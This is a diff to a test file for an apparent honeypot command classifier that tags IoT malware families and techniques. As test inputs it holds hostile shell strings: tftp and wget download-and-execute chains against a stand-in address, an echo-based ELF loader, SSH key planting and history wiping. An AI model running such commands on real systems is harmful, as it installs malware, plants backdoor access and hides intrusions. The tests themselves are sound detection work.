@@ -20,10 +20,15 @@ def test_families_and_techniques():
               "chmod 777 bins.sh; sh bins.sh; tftp 192.0.2.1 -c get mips; ./mips; ./arm7")
     assert tags(gafgyt) == ["family:gafgyt", "technique:multi-arch"]
     assert tags("wget http://192.0.2.1/Mozi.m -O /tmp/x") == ["family:mozi"]
-    assert "technique:echo-loader" in tags("echo -ne '\\x7f\\x45\\x4c\\x46\\x01' > .x")
+    loader = "echo -ne '\\x7f\\x45\\x4c\\x46\\x01\\x01\\x01\\x00\\x00\\x00' >> .x"
+    assert "technique:echo-loader" in tags(loader)
+    # A short hex echo with no file is a check (YTVJEG, ECCHI), not a loader.
+    assert "technique:echo-loader" not in tags("/bin/busybox echo -e '\\x59\\x54\\x56'")
+    assert "technique:arch-probe" in tags("dd bs=52 count=1 if=/bin/ls")
+    assert "technique:arch-probe" in tags("cat /bin/echo | head -n 1")
     assert tags("echo ssh-rsa AAAA >> ~/.ssh/authorized_keys; history -c") == [
         "technique:ssh-key", "technique:wipe-tracks"]
-    assert tags("uname -a; cat /proc/cpuinfo") == []
+    assert tags("uname -a; cat /proc/cpuinfo") == ["technique:arch-probe"]
     assert dict(match(mirai))["family:mirai"].startswith("enable")
     assert intent("family:mirai") == "malicious"
     assert describe("technique:ssh-key")["name"] == "SSH key planted"
